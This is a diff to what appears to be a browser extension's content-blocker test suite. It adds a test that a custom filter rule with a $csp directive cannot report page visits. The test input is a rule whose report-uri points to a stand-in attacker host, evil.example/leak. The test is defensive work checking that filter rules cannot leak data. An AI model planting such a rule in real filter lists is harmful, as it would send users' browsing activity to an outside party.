@@ -379,6 +379,11 @@ try {
     await until(async () => (await msg({ type: 'getOptions' })).engine.state === 'ready'); await sleep(500)
     p = await open('https://news.example/pick')
     check('attack: filter rules cannot send anything through CSS', await until(() => p.run('getComputedStyle(document.querySelector("#keep")).opacity === "0.5"'), 5000) && !hit('evil.example').length, hit('evil.example'))
+    await p.close()
+    await msg({ type: 'setGlobal', patch: { customFilters: "||news.example^$csp=img-src 'none'; report-uri https://evil.example/leak\n" } })
+    await until(async () => (await msg({ type: 'getOptions' })).engine.state === 'ready'); await sleep(500)
+    p = await open('https://news.example/unsafe'); await sleep(500)
+    check('attack: a $csp rule works but cannot report the visit', !hit('ref.png').length && !hit('evil.example').length, seen.map((r) => r.url))
     await p.close(); await reset()
     if (!ff) {
       const warning = `chrome-extension://${id}/pages/https.html?url=${encodeURIComponent('http://victim.example/')}`
